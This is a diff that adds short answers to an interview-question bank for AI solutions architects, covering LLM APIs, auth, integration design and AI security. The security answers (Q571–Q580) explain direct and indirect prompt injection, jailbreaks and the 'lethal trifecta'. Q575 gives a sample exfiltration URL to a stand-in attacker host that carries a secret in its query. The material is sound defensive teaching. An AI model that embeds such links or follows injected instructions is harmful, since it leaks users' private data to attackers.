@@ -1,3 +1,4 @@
+<!-- {% raw %} -->
 # AI Solutions Architect — 1000 Interview Questions
 
 **Target roles:** AI Solutions Architect, Principal AI Architect, Applied AI Architect, Forward Deployed Architect
@@ -5149,165 +5150,790 @@ Every question has a simple-English **Answer** right below it. Click a topic to 
 
 **Q491.** Describe the anatomy of an LLM API request and response.
 
+<!-- answer -->
+> **Answer:** **Request:** the endpoint and auth header (API key or token), plus a JSON body with the model name, messages (system and user/assistant turns), optional tools, maximum output length, and options (streaming, output format).
+>
+> **Response:** an ID, the model used, the content (text and/or tool calls), a stop reason (finished, length limit, tool call), and usage (input and output token counts, used for billing).
+
 **Q492.** What is the difference between synchronous, streaming, and batch inference APIs?
+
+<!-- answer -->
+> **Answer:**
+>
+> - **Synchronous:** send a request, wait, get the full answer. Simple; good for short tasks.
+> - **Streaming:** the answer arrives in small pieces as it is generated. Good for chat (feels faster).
+> - **Batch:** send many requests together; results come back later (minutes to hours) at lower cost. Good for offline work.
 
 **Q493.** Explain server-sent events and why LLM APIs use them.
 
+<!-- answer -->
+> **Answer:** **Server-sent events (SSE)** keep one HTTP connection open and the server sends a series of small messages ("events") as they are ready.
+>
+> LLM APIs use it because answers are generated token by token — SSE lets users see text right away instead of waiting for the full answer. It is simple and works over normal HTTP.
+
 **Q494.** What HTTP status codes should an LLM client handle explicitly?
+
+<!-- answer -->
+> **Answer:**
+>
+> - **400:** bad request — fix the request; don't retry.
+> - **401/403:** auth problems — check keys/permissions; don't retry.
+> - **404:** wrong model or endpoint.
+> - **408/timeouts:** retry with backoff.
+> - **413:** request too large — shorten it.
+> - **429:** rate limited — wait (respect `retry-after`) and retry.
+> - **500/502/503:** server errors — retry with backoff.
+> - **529 (or similar):** provider overloaded — retry or fail over.
 
 **Q495.** Explain exponential backoff with jitter and why jitter matters.
 
+<!-- answer -->
+> **Answer:** **Exponential backoff:** wait longer after each failure (1s, 2s, 4s, 8s…).
+>
+> **Jitter:** add a random amount to each wait.
+>
+> Jitter matters because without it, many clients that failed at the same moment retry at the same moment again, causing another overload spike. Randomness spreads retries out.
+
 **Q496.** What is idempotency and how do you implement it for a non-deterministic API?
+
+<!-- answer -->
+> **Answer:** Idempotency means doing the same request twice has the same effect as once.
+>
+> For AI APIs: the client sends a unique **idempotency key** with the request. The server saves the result for that key. If the same key arrives again (a retry), the server returns the **saved result** instead of calling the model again — so no duplicate actions and the same answer, even though the model itself is non-deterministic.
 
 **Q497.** Define rate limiting by requests, tokens, and concurrency.
 
+<!-- answer -->
+> **Answer:**
+>
+> - **Requests per minute:** how many calls you can make.
+> - **Tokens per minute:** how much text (input and/or output) you can process.
+> - **Concurrency:** how many requests can run at the same time.
+>
+> LLM providers usually limit all three; whichever runs out first stops you.
+
 **Q498.** What is a token bucket vs. a leaky bucket algorithm?
+
+<!-- answer -->
+> **Answer:**
+>
+> - **Token bucket:** a bucket fills with "tokens" at a steady rate; each request uses tokens. Allows **bursts** up to the bucket size.
+> - **Leaky bucket:** requests enter a queue and leave at a **fixed rate**. Smooths traffic, no bursts.
+>
+> Token bucket is more common for API limits.
 
 **Q499.** Explain the difference between a hard rate limit and a soft quota.
 
+<!-- answer -->
+> **Answer:**
+>
+> - **Hard rate limit:** requests above the limit are **rejected** right away (for example 429).
+> - **Soft quota:** a target or budget; going over triggers **warnings**, slowdowns, or review, but requests may still go through for a while.
+>
+> Use hard limits to protect systems and soft quotas to manage budgets.
+
 **Q500.** What is API versioning and how should an AI platform handle it?
+
+<!-- answer -->
+> **Answer:** API versioning lets you change an API without breaking existing users (for example `/v1/` vs `/v2/`, or a version header).
+>
+> An AI platform should: version its own APIs, pin **model versions** too (behavior changes even without API changes), announce deprecations with dates, and run old and new versions side by side during migration.
 
 **Q501.** Define a webhook and when you'd use one instead of polling.
 
+<!-- answer -->
+> **Answer:** A **webhook** is a URL you give to another system; it **calls you** when something happens (for example "batch finished").
+>
+> Use webhooks instead of polling when events are rare or unpredictable — polling wastes requests and adds delay.
+
 **Q502.** Explain OAuth 2.0 authorization code flow vs. client credentials flow.
+
+<!-- answer -->
+> **Answer:**
+>
+> - **Authorization code flow:** for apps acting **on behalf of a user**. The user logs in and consents; the app gets a code and exchanges it for tokens. (Use PKCE for public apps.)
+> - **Client credentials flow:** for **machine-to-machine** calls with no user. The app uses its own ID and secret to get a token.
 
 **Q503.** What is a service account and when is it the wrong choice?
 
+<!-- answer -->
+> **Answer:** A service account is an identity for a program, not a person.
+>
+> It's the **wrong choice** when the action should respect a specific **user's permissions** — for example an assistant reading documents. A service account with broad access could show users data they shouldn't see. Use delegated user tokens instead.
+
 **Q504.** Define token exchange and on-behalf-of flows.
+
+<!-- answer -->
+> **Answer:** **Token exchange / on-behalf-of (OBO):** a service receives a user's token and exchanges it for a new token to call another service **as that same user**, often with narrower scopes.
+>
+> This keeps the user's identity and permissions across a chain of services.
 
 **Q505.** What is mTLS and when would you require it?
 
+<!-- answer -->
+> **Answer:** **mTLS (mutual TLS):** both the client and the server show certificates and verify each other, not just the server.
+>
+> Require it for service-to-service traffic inside sensitive systems (zero-trust networks), for partner integrations, and for high-security APIs.
+
 **Q506.** Explain the difference between an API key, a bearer token, and a signed request.
+
+<!-- answer -->
+> **Answer:**
+>
+> - **API key:** a long secret string identifying the caller. Simple, but long-lived and easy to leak.
+> - **Bearer token:** a (usually short-lived) token, like an OAuth access token; whoever holds it can use it.
+> - **Signed request:** each request is signed with a secret key (for example AWS SigV4), proving the sender and that the request wasn't changed. More secure; the secret is never sent.
 
 **Q507.** What is a circuit breaker and what states does it have?
 
+<!-- answer -->
+> **Answer:** A **circuit breaker** stops calling a failing service for a while to prevent wasted calls and cascading failures.
+>
+> States:
+>
+> - **Closed:** normal; calls go through.
+> - **Open:** too many failures; calls fail fast without trying.
+> - **Half-open:** after a pause, a few test calls are allowed; if they succeed, close; if not, open again.
+
 **Q508.** Define bulkhead isolation.
+
+<!-- answer -->
+> **Answer:** **Bulkhead isolation** separates resources (thread pools, connections, queues) for different dependencies or customers, like watertight compartments on a ship. If one dependency becomes slow, it only uses up its own compartment, and the rest of the system keeps working.
 
 **Q509.** What is a dead letter queue and where does it fit in an AI pipeline?
 
+<!-- answer -->
+> **Answer:** A **dead letter queue (DLQ)** stores messages that failed processing after several retries, so they don't block the queue or get lost.
+>
+> In an AI pipeline: documents that fail parsing or embedding, or requests that keep failing, go to the DLQ for investigation and reprocessing.
+
 **Q510.** Explain the difference between at-least-once and exactly-once delivery.
+
+<!-- answer -->
+> **Answer:**
+>
+> - **At-least-once:** every message is delivered, but maybe more than once (duplicates possible). Common and simpler.
+> - **Exactly-once:** each message has its effect only once. Hard to achieve; usually done with at-least-once delivery plus idempotent processing.
 
 **Q511.** What is backpressure and how do you signal it to callers?
 
+<!-- answer -->
+> **Answer:** **Backpressure** means telling callers to slow down when the system is overloaded.
+>
+> Signal it with: `429 Too Many Requests` or `503` with a `Retry-After` header, queue-full errors, or slowing down acceptance of new work — so callers wait instead of piling on.
+
 **Q512.** Define an API contract and how you'd test it.
+
+<!-- answer -->
+> **Answer:** An **API contract** is the agreed definition of an API: endpoints, request and response formats, errors, and behavior (often an OpenAPI spec).
+>
+> Test it with **contract tests**: automated checks that the provider returns what the contract says and that consumers work with it (for example with tools like Pact or schema validation in CI).
 
 **Q513.** What is GraphQL's relevance, if any, to AI APIs?
 
+<!-- answer -->
+> **Answer:** GraphQL lets clients request exactly the fields they need in one query.
+>
+> For AI: it can be a flexible data source for agents (fetch exactly what's needed), but letting an LLM write GraphQL freely is risky (huge or slow queries). Usually wrap it in fixed tools with limits. It is not common for the model APIs themselves.
+
 **Q514.** Explain gRPC vs. REST for inference services.
 
+<!-- answer -->
+> **Answer:**
+>
+> - **gRPC:** binary, fast, strongly typed, supports streaming both ways. Good for internal service-to-service inference calls with high throughput.
+> - **REST (HTTP/JSON):** simple, widely supported, easy to debug. Good for public and cross-team APIs.
+>
+> Many systems use gRPC internally and REST at the edge.
+
 **Q515.** What is an OpenAPI spec's role in tool definition for agents?
+
+<!-- answer -->
+> **Answer:** An OpenAPI spec describes REST endpoints and their parameters. It can be used to **automatically generate tool definitions** (names, inputs) for agents.
+>
+> But it usually needs manual work: choosing which endpoints to expose, writing better "when to use" descriptions, and setting risk levels.
 
 ### 6.2 Intermediate & Scenario (Q516–Q570)
 
 **Q516.** Design an AI gateway: what are its responsibilities?
 
+<!-- answer -->
+> **Answer:** Responsibilities:
+>
+> - Authentication and identity of callers.
+> - Routing to models/providers, with failover.
+> - Rate limits, quotas, and budgets.
+> - Logging, tracing, and cost tracking.
+> - Security: PII redaction, content filters, policy checks.
+> - Caching.
+> - Streaming support.
+> - A single, stable API for all apps.
+
 **Q517.** How do you implement per-tenant token quotas in a gateway?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Identify the tenant from the API key or token.
+> - Keep counters (for example in Redis) of tokens used per tenant per minute and per month.
+> - Before each request, estimate tokens; reject or queue if over the quota.
+> - After the response, update with actual tokens used.
+> - Alerts at thresholds and dashboards per tenant.
 
 **Q518.** Design a request routing layer that considers model health, cost, and latency.
 
+<!-- answer -->
+> **Answer:**
+>
+> - Keep live data on each model: health (error rates), latency, and cost.
+> - Rules decide: allowed models for this request (policy) → among healthy ones, pick by priority (cheapest that meets quality and latency needs).
+> - Circuit breakers remove unhealthy models.
+> - Log the routing decision.
+
 **Q519.** How do you handle streaming responses through a gateway without losing observability?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Pass the stream through chunk by chunk (no buffering).
+> - Count tokens as they pass (or read final usage events).
+> - Record timing: time to first token and total time.
+> - Write the log entry when the stream ends (including partial results if cancelled).
+> - Attach the trace ID to everything.
 
 **Q520.** Design a retry strategy for streaming requests that fail mid-stream.
 
+<!-- answer -->
+> **Answer:**
+>
+> - If the failure happens **before any output** reaches the user, retry silently.
+> - If it happens **mid-stream**, either restart and tell the UI to clear and redraw, or ask the model to continue from the partial text.
+> - Limit retries and show an error with a retry button if they fail.
+> - Use idempotency keys for any actions.
+
 **Q521.** How do you architect timeouts across a chain of five services ending in an LLM call?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Set one **overall deadline** at the start (for example 10 seconds).
+> - Pass the remaining time to each service (deadline propagation).
+> - Each service's timeout is shorter than its caller's.
+> - Retry at only one layer to avoid multiplying retries.
+> - Give the LLM call most of the budget.
 
 **Q522.** Design an approach for handling long-running inference behind a synchronous HTTP API.
 
+<!-- answer -->
+> **Answer:**
+>
+> - Accept the request and return **202 Accepted** with a job ID immediately.
+> - Run the inference in the background (queue + worker).
+> - The client polls a status endpoint or gets a webhook when done.
+> - Or use streaming to keep the connection active and show progress.
+
 **Q523.** How do you expose an AI capability as an internal API that 40 teams can consume?
+
+<!-- answer -->
+> **Answer:**
+>
+> - A versioned internal API (REST or SDK) with clear docs.
+> - Self-service API keys per team.
+> - Per-team quotas and usage dashboards.
+> - Examples, templates, and support channels.
+> - Stable contracts, SLAs, and deprecation policies.
 
 **Q524.** Design the SDK you'd give internal teams. What does it hide and what does it expose?
 
+<!-- answer -->
+> **Answer:** **Hide:** auth details, retries and backoff, provider differences, logging/tracing setup, and PII handling.
+>
+> **Expose:** simple functions (chat, stream, embed, structured output), model choice by logical names, prompt versions, metadata tags (team, feature), and access to raw options when needed.
+
 **Q525.** How do you handle API contract changes when consumers are agents, not humans?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Agents are sensitive to changes in tool names, descriptions, and response formats.
+> - Version the tools; don't change existing ones in breaking ways.
+> - Add new versions alongside old ones.
+> - Run agent eval tests against new versions before switching.
+> - Monitor agent success rates after changes.
 
 **Q526.** Design an approach to convert 300 existing REST endpoints into agent-usable tools.
 
+<!-- answer -->
+> **Answer:**
+>
+> - Do not expose all 300. Analyze which endpoints users really need.
+> - Group them into task-level tools (maybe 20–40).
+> - Generate a first draft from OpenAPI specs; then improve names and descriptions by hand.
+> - Add risk levels, permissions, and approvals for write tools.
+> - Test tool selection with an agent eval set.
+
 **Q527.** How would you decide which endpoints become MCP tools and which stay REST-only?
+
+<!-- answer -->
+> **Answer:**
+>
+> - **MCP tools:** endpoints that support common user tasks agents need (search, read, simple safe actions).
+> - **REST only:** admin operations, bulk/system operations, risky or rarely used endpoints, and very complex ones.
+>
+> Start small and add more as real needs appear.
 
 **Q528.** Design an integration between an LLM application and an event-driven architecture.
 
+<!-- answer -->
+> **Answer:**
+>
+> - AI processing services **subscribe** to events (for example "ticket created").
+> - They process the event (call the LLM) and **publish** new events with results ("ticket classified").
+> - Use queues for buffering, retries, and dead-letter handling.
+> - Make processing idempotent.
+
 **Q529.** How do you handle ordering guarantees when AI processing is asynchronous?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Partition events by an entity key (for example ticket ID) so events for the same entity are processed in order.
+> - Include version numbers or timestamps and ignore older updates.
+> - Process one event at a time per entity if strict order is needed.
 
 **Q530.** Design an approach for AI-driven writes into a system of record with optimistic locking.
 
+<!-- answer -->
+> **Answer:**
+>
+> - Read the record with its **version number** (or ETag).
+> - The AI proposes changes.
+> - Write back with "update only if version still = X."
+> - If the version changed (someone else edited it), reload, re-check, and retry or ask a human.
+
 **Q531.** How do you architect an integration when the source system rate-limits you at 10 requests/second?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Put calls behind a rate limiter (10/s) with a queue.
+> - Batch requests if the API supports it.
+> - Cache results.
+> - Use change events or delta queries instead of full scans.
+> - Prioritize important requests.
 
 **Q532.** Design a bulk data synchronization pattern between a SaaS system and a vector store.
 
+<!-- answer -->
+> **Answer:**
+>
+> - First load: bulk export or paginated bulk API.
+> - Ongoing: incremental sync with change events or "modified since" queries.
+> - Store IDs, versions, and timestamps to detect changes.
+> - Handle deletes.
+> - Regular reconciliation to catch missed changes.
+
 **Q533.** How do you handle schema drift in an upstream API that your agent depends on?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Validate responses against expected schemas; alert on new or missing fields.
+> - Use an adapter layer that maps the API to your internal model — fix changes in one place.
+> - Contract tests run daily.
+> - Make code tolerant of extra fields.
 
 **Q534.** Design an anti-corruption layer between an AI platform and a legacy ERP.
 
+<!-- answer -->
+> **Answer:** An **anti-corruption layer** is a translation service between your clean AI platform and the messy legacy ERP.
+>
+> - It converts ERP formats and codes into clear business objects.
+> - Hides old protocols and quirks.
+> - Handles retries and errors.
+>
+> The AI platform only talks to this layer, never directly to the ERP.
+
 **Q535.** How would you architect an integration where the legacy system only supports flat-file exchange?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Create files in the required format on a schedule (for example nightly CSV).
+> - Transfer via SFTP with encryption.
+> - Read response files and process them.
+> - Track each file with IDs, checksums, and status.
+> - Alert on missing or failed files.
 
 **Q536.** Design a webhook receiver that handles bursts of 100,000 events triggered by an AI action.
 
+<!-- answer -->
+> **Answer:**
+>
+> - The receiver only validates and quickly writes each event to a queue/stream, then returns 200.
+> - Workers process from the queue at a safe pace.
+> - Autoscale receivers and workers.
+> - Deduplicate by event ID.
+> - Use rate limits and backpressure.
+
 **Q537.** How do you secure webhooks from spoofing?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Verify a **signature** (HMAC with a shared secret) on every webhook.
+> - Check timestamps to block replays.
+> - Use HTTPS only.
+> - Allowlist sender IPs if possible.
+> - Reject unsigned or old requests.
 
 **Q538.** Design a callback architecture for asynchronous batch inference completion.
 
+<!-- answer -->
+> **Answer:**
+>
+> - When submitting the batch, save the job ID and a callback URL (or poll).
+> - When the provider finishes, receive the webhook (or detect completion by polling).
+> - A worker downloads results, matches them by ID, and processes them.
+> - Notify the next system or user.
+
 **Q539.** How do you handle partial success in a bulk API call to a model provider?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Results include per-item status.
+> - Save successful items.
+> - Retry failed items (only those) in a new batch.
+> - Send permanent failures to a review queue.
 
 **Q540.** Design an approach for API cost attribution down to the end user.
 
+<!-- answer -->
+> **Answer:**
+>
+> - Every request carries end-user ID, tenant, and feature (validated by the gateway).
+> - Calculate cost per request from token usage and prices.
+> - Store cost records in a data warehouse.
+> - Aggregate by user, tenant, and feature.
+
 **Q541.** How do you architect multi-region API routing for data residency compliance?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Store each user's data region.
+> - The routing layer sends requests only to endpoints in allowed regions.
+> - If no allowed region is available, fail rather than send elsewhere.
+> - Logs also stay in the region.
 
 **Q542.** Design an approach for API-level canary releases of a new model version.
 
+<!-- answer -->
+> **Answer:**
+>
+> - The gateway sends a small share of traffic (for example 5%) to the new model version.
+> - Sticky by user.
+> - Compare quality, errors, latency, and cost.
+> - Increase gradually or roll back automatically.
+
 **Q543.** How do you handle a provider's breaking API change with 100 downstream consumers?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Your gateway or adapter absorbs the change: update the adapter once.
+> - Keep your own API the same for the 100 consumers.
+> - Test with consumer contract tests.
+> - If your API must change, version it and give consumers time to migrate.
 
 **Q544.** Design the error taxonomy your AI API returns. What do consumers need to distinguish?
 
+<!-- answer -->
+> **Answer:** Consumers need to tell apart:
+>
+> - **Client errors** (bad input, not allowed) — don't retry.
+> - **Rate limits/quota** — retry later.
+> - **Temporary server/provider errors** — retry.
+> - **Timeouts.**
+> - **Safety/policy blocks** — show a message; don't retry.
+> - **Content/validation problems** (output didn't meet schema).
+>
+> Each error has a code, message, and whether it is retryable.
+
 **Q545.** How do you architect graceful degradation when a dependency's latency spikes 10x?
+
+<!-- answer -->
+> **Answer:**
+>
+> - Use timeouts so slow calls fail quickly.
+> - Circuit breakers to stop calling the slow dependency.
+> - Fallbacks: cached data, defaults, or partial answers.
+> - Bulkheads so the slow dependency doesn't block other work.
+> - Show users a reduced experience.
 
 **Q546.** Design a request coalescing strategy for identical concurrent queries.
 
+<!-- answer -->
+> **Answer:** Request coalescing: when many identical requests arrive at once, send **one** request to the model and share the result with all waiting callers.
+>
+> - Use a key (hash of the request).
+> - The first request runs; others wait for its result.
+> - Then store the result in cache.
+
 **Q547.** How do you handle authentication for an agent that acts as multiple different users?
+
+<!-- answer -->
+> **Answer:**
+>
+> - For each task, use the token of the **user the task is for** (delegated OAuth tokens), not one shared identity.
+> - Store tokens securely per user.
+> - Every action is logged with the user and agent IDs.
+> - Never mix tokens between users.
 
 **Q548.** Design an approach to propagate user identity through a chain: UI → gateway → agent → tool → system of record.
 
+<!-- answer -->
+> **Answer:**
+>
+> - The UI gets the user's token (SSO).
+> - The gateway validates it and passes a signed identity token on.
+> - The agent receives the identity and passes it with each tool call.
+> - Tools use token exchange (OBO) to call the system of record **as the user**.
+> - Each step logs the user ID.
+
 **Q549.** How do you prevent the confused-deputy problem in an AI integration layer?
+
+<!-- answer -->
+> **Answer:** Confused deputy: a powerful service is tricked into using its power for someone who shouldn't have it.
+>
+> Prevent it:
+>
+> - Act with the **user's** permissions, not a powerful service account.
+> - Check authorization on every request.
+> - Do not let content (documents, emails) trigger actions without checks.
+> - Require approval for risky actions.
 
 **Q550.** Design an API design review checklist specifically for AI-consumed APIs.
 
+<!-- answer -->
+> **Answer:** Checklist:
+>
+> - Clear names and descriptions for each operation.
+> - Small, focused responses (only needed fields).
+> - Clear, helpful error messages.
+> - Pagination and limits.
+> - Idempotency for writes.
+> - Clear permission model.
+> - Read vs. write separation.
+> - Stable, versioned contracts.
+> - Rate limits.
+
 **Q551.** `[SFDC]` Design the integration architecture between an LLM platform and Salesforce using Platform Events and REST.
+
+<!-- answer -->
+> **Answer:**
+>
+> - **Salesforce → AI:** Platform Events (or Change Data Capture) publish record changes; the AI platform subscribes and processes them.
+> - **AI → Salesforce:** REST API calls to read and update records (with user permissions, via Connected App OAuth).
+> - Use a middleware layer for retries and error handling.
+> - Respect API limits and log all calls.
 
 **Q552.** `[SFDC]` How do you handle Salesforce governor limits when an agent triggers bulk operations?
 
+<!-- answer -->
+> **Answer:** Governor limits cap how much work one Salesforce transaction can do.
+>
+> - Use the **Bulk API** for large operations.
+> - Batch updates (for example 200 records per call).
+> - Use asynchronous Apex (Queueable, Batch Apex) for heavy work.
+> - Rate-limit the agent's requests.
+> - Monitor API usage.
+
 **Q553.** `[MSFT]` Design an integration with Microsoft Graph including permission scoping and throttling.
+
+<!-- answer -->
+> **Answer:**
+>
+> - Request only needed Graph permissions (least privilege); prefer delegated permissions.
+> - Admin consent where required.
+> - Handle throttling (429) with `Retry-After`.
+> - Use delta queries and `$batch` to reduce calls.
+> - Use change notifications (webhooks) instead of polling.
 
 **Q554.** `[AWS]` Design an event-driven AI pipeline with EventBridge, SQS, Lambda, and Bedrock.
 
+<!-- answer -->
+> **Answer:**
+>
+> - **EventBridge** receives business events.
+> - Rules send them to **SQS** queues (buffering, retries, DLQ).
+> - **Lambda** functions read from SQS and call **Bedrock**.
+> - Results are written to a database or published back to EventBridge.
+> - Monitor with CloudWatch.
+
 **Q555.** `[GOOG]` Design an integration using Pub/Sub and Cloud Run for asynchronous AI processing.
+
+<!-- answer -->
+> **Answer:**
+>
+> - Events are published to **Pub/Sub** topics.
+> - Pub/Sub pushes messages to a **Cloud Run** service (or Cloud Run pulls them).
+> - Cloud Run calls the AI model (Vertex AI) and stores results.
+> - Dead-letter topics for failures; autoscaling Cloud Run.
 
 **Q556.** `[ANTH]` Design an MCP server that fronts three internal systems, including auth and error semantics.
 
+<!-- answer -->
+> **Answer:**
+>
+> - One MCP server with tools grouped by system (for example `crm.*`, `tickets.*`, `docs.*`).
+> - **Auth:** OAuth with the company IdP; token exchange to call each system as the user.
+> - **Errors:** standard messages — "not found," "access denied," "rate limited, retry later," "system unavailable" — so the model knows what to do next.
+> - Logging, timeouts, and rate limits per system.
+
 **Q557.** `[OAI]` Design a public-facing API for an AI product with tiered rate limits and abuse protection.
+
+<!-- answer -->
+> **Answer:**
+>
+> - API keys per customer; tiers (free, pro, enterprise) with different rate and token limits.
+> - Rate limiting at the edge (per key and per IP).
+> - Abuse protection: bot detection, content safety filters, usage monitoring, automatic blocking of abusive keys.
+> - Clear docs, error codes, and usage dashboards.
 
 **Q558.** An integration works for 99% of records and fails for a specific 1%. Design your investigation.
 
+<!-- answer -->
+> **Answer:**
+>
+> - Collect the failing 1% and compare them with successful ones.
+> - Look for patterns: special characters, large sizes, missing fields, certain languages or record types.
+> - Check error logs for those records.
+> - Reproduce with one record, fix, add a test.
+
 **Q559.** Design an approach for replaying failed AI processing without duplicating side effects.
+
+<!-- answer -->
+> **Answer:**
+>
+> - Record each item's status and the side effects already done (with idempotency keys).
+> - When replaying, skip completed side effects.
+> - Only reprocess failed items.
+> - Use idempotent operations everywhere.
 
 **Q560.** How do you architect testing for an integration you cannot call in a test environment?
 
+<!-- answer -->
+> **Answer:**
+>
+> - Use **mocks** based on the API's documentation or recorded responses.
+> - Contract tests against the spec.
+> - Test carefully in production with read-only or small, safe operations (with the owner's permission).
+> - Feature flags to turn the integration on gradually.
+
 **Q561.** Design an approach to migrate integrations from point-to-point to a hub model.
+
+<!-- answer -->
+> **Answer:**
+>
+> - Introduce a central integration hub (iPaaS, event bus, or API gateway).
+> - Move integrations one by one, starting with the most important or troublesome.
+> - Run old and new in parallel and compare results.
+> - Retire point-to-point links after each move.
 
 **Q562.** How do you handle a downstream system that returns 200 OK with an error body?
 
+<!-- answer -->
+> **Answer:**
+>
+> - Do not trust the status code alone; parse the response body.
+> - Detect error fields and treat them as failures.
+> - Map them to your standard error types.
+> - Ask the system owner to fix it if possible.
+
 **Q563.** Design the observability for an integration chain spanning six systems.
+
+<!-- answer -->
+> **Answer:**
+>
+> - Distributed tracing with one trace ID across all six systems.
+> - Log each call with status, timing, and payload size.
+> - Metrics per system: errors, latency, volume.
+> - One dashboard showing the whole chain.
+> - Alerts per hop.
 
 **Q564.** How do you handle very large payloads (50MB documents) through an API chain?
 
+<!-- answer -->
+> **Answer:**
+>
+> - Do not send big files through every service.
+> - Upload the file to object storage once and pass a **reference** (URL or ID).
+> - Services read the file directly when needed.
+> - Use streaming or chunked uploads.
+
 **Q565.** Design an approach for streaming a model response into a downstream system incrementally.
+
+<!-- answer -->
+> **Answer:**
+>
+> - Read the model stream piece by piece.
+> - Send chunks to the downstream system as they arrive (for example through a stream or websocket).
+> - Mark the start and end clearly so the receiver knows when it is complete.
+> - Handle errors with a final "failed" message.
 
 **Q566.** How do you architect for a partner that can only consume a nightly file?
 
+<!-- answer -->
+> **Answer:**
+>
+> - Collect AI results during the day in a database.
+> - Each night, export them into the agreed file format.
+> - Deliver by SFTP or cloud storage.
+> - Track file delivery and errors.
+
 **Q567.** Design an integration pattern for AI results that must reach five consumers with different formats.
+
+<!-- answer -->
+> **Answer:**
+>
+> - Publish the result **once** to an event bus in a standard internal format.
+> - Each consumer has an adapter that converts to its own format.
+> - Consumers subscribe independently.
 
 **Q568.** How do you version tools exposed to agents when older agents still depend on the old shape?
 
+<!-- answer -->
+> **Answer:**
+>
+> - Keep the old tool version available.
+> - Add the new version with a different name or version field.
+> - Older agents keep using the old version until migrated.
+> - Track usage and retire the old version later.
+
 **Q569.** Design the deprecation policy for AI APIs consumed by autonomous agents.
 
+<!-- answer -->
+> **Answer:**
+>
+> - Announce deprecations well in advance (for example 90 days).
+> - Give machine-readable deprecation notices (headers, registry status).
+> - Keep old versions working until the deadline.
+> - Track which agents still use old versions and notify their owners.
+> - After retirement, return clear errors.
+
 **Q570.** Whiteboard the complete integration architecture for an AI assistant that reads and writes across CRM, ITSM, and HR systems.
+
+<!-- answer -->
+> **Answer:**
+>
+> - **Front end** (chat UI) → **AI gateway** → **agent orchestrator**.
+> - **Tools / MCP servers** for CRM, ITSM, and HR, each calling the system as the user (token exchange).
+> - **Read tools** auto-allowed; **write tools** need confirmation; HR data highly restricted.
+> - **Event bus** for async updates (ticket changes, HR events).
+> - **Observability**: tracing, audit logs, cost tracking.
+> - **Security**: SSO, policies, PII redaction.
 
 ---
 
@@ -5321,23 +5947,86 @@ Every question has a simple-English **Answer** right below it. Click a topic to 
 
 **Q571.** What is prompt injection and how does it differ from jailbreaking?
 
+<!-- answer -->
+> **Answer:**
+>
+> - **Prompt injection:** someone puts instructions into the input (or into content the model reads) to make the **application** do something it shouldn't, like leaking data or calling tools.
+> - **Jailbreaking:** tricking the **model** into ignoring its safety rules (for example to produce harmful content).
+>
+> Injection attacks the app around the model; jailbreaks attack the model's safety training.
+
 **Q572.** Explain direct vs. indirect prompt injection.
+
+<!-- answer -->
+> **Answer:**
+>
+> - **Direct injection:** the attacker types the malicious instructions straight into the chat.
+> - **Indirect injection:** the instructions are hidden in content the model reads — a web page, email, document, or tool result — and the user may not know.
+>
+> Indirect is more dangerous because it can hit any user.
 
 **Q573.** What is the OWASP Top 10 for LLM Applications? Name and explain each.
 
+<!-- answer -->
+> **Answer:** OWASP Top 10 for LLM Applications (2025 list):
+>
+> 1. **Prompt Injection** — inputs that change the model's behavior.
+> 2. **Sensitive Information Disclosure** — leaking private data.
+> 3. **Supply Chain** — risky models, datasets, or plugins from third parties.
+> 4. **Data and Model Poisoning** — bad data inserted into training or knowledge bases.
+> 5. **Improper Output Handling** — using model output unsafely (for example running it as code).
+> 6. **Excessive Agency** — giving the AI too many permissions or actions.
+> 7. **System Prompt Leakage** — exposing hidden instructions or secrets in the prompt.
+> 8. **Vector and Embedding Weaknesses** — attacks or leaks through RAG and vector stores.
+> 9. **Misinformation** — confident but false outputs.
+> 10. **Unbounded Consumption** — uncontrolled usage that causes high costs or outages.
+
 **Q574.** Define the lethal trifecta: private data, untrusted content, and external communication.
+
+<!-- answer -->
+> **Answer:** The **lethal trifecta** is when one AI system has all three:
+>
+> 1. Access to **private data**.
+> 2. Exposure to **untrusted content** (emails, web pages).
+> 3. The ability to **communicate externally** (send emails, call URLs).
+>
+> Together, an attacker can hide instructions in content that make the AI send private data to them. Remove at least one of the three, or require approval.
 
 **Q575.** What is data exfiltration via model output, and how does it happen?
 
+<!-- answer -->
+> **Answer:** The model is tricked into putting private data into its output in a way that sends it out — for example a link or image URL containing the data (`https://attacker.com/?q=SECRET`). When the user's browser loads the image or the user clicks the link, the data goes to the attacker. Block untrusted links and images and filter outputs.
+
 **Q576.** Explain training data extraction risk.
+
+<!-- answer -->
+> **Answer:** Training data extraction: attackers craft prompts that make a model repeat pieces of its **training data** word for word — which might include private information, secrets, or copyrighted text. Risk is higher for models fine-tuned on private data. Mitigate by cleaning training data and filtering outputs.
 
 **Q577.** What is model inversion?
 
+<!-- answer -->
+> **Answer:** **Model inversion:** an attacker uses the model's outputs (answers or confidence scores) to **reconstruct sensitive information** about the training data — for example recovering details about a person who was in the dataset.
+
 **Q578.** Define excessive agency in the OWASP LLM context.
+
+<!-- answer -->
+> **Answer:** **Excessive agency** means the AI has **more power than it needs**: too many tools, too-broad permissions, or the ability to act without approval. If it is tricked or makes a mistake, the damage is bigger. Fix it with least privilege, fewer tools, and human approval for risky actions.
 
 **Q579.** What is insecure output handling and give a concrete example.
 
+<!-- answer -->
+> **Answer:** Insecure output handling means trusting the model's output and passing it straight into another system.
+>
+> Example: a model's answer is inserted into a web page without escaping, and it contains `<script>` code → cross-site scripting (XSS). Or model-generated SQL is run directly → SQL injection. Always validate and escape outputs.
+
 **Q580.** Explain supply chain risk for AI systems, including model and dataset provenance.
+
+<!-- answer -->
+> **Answer:** Supply chain risk: problems that come from third-party parts — pre-trained models, datasets, libraries, plugins, MCP servers.
+>
+> Risks: hidden backdoors, poisoned data, malicious code, unclear licenses.
+>
+> Mitigate: use trusted sources, check model and dataset **provenance** (where they came from, who made them), verify hashes/signatures, scan dependencies, and review licenses.
 
 **Q581.** What is a system prompt leak and how serious is it?
 
@@ -6290,3 +6979,4 @@ Reproduce → isolate the layer (retrieval / prompt / model / tool / downstream)
 | 8 | 12 | Company-specific and behavioral rehearsal |
 
